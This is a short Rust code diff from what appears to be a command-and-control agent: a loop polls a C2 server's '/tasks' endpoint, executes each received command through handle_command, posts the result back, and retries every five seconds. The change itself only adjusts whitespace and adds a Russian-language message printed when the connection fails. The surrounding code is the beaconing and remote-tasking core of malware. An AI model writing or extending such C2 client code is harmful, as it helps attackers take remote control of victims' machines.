@@ -32,7 +32,7 @@ async fn main() {
         let pool_url = format!("{}/tasks", c2_server_url);
 
         if let Ok(response) = client.get(&pool_url).send().await {
-
+            
             if let Ok(command) = response.json::<Command>().await {  
                 
                 let result_response = handle_command(command);
@@ -43,6 +43,8 @@ async fn main() {
                     .send()
                     .await;
             }
+        } else {
+            println!("Не удалось установить соединение с сервером");
         }
 
         tokio::time::sleep(std::time::Duration::from_secs(5)).await;
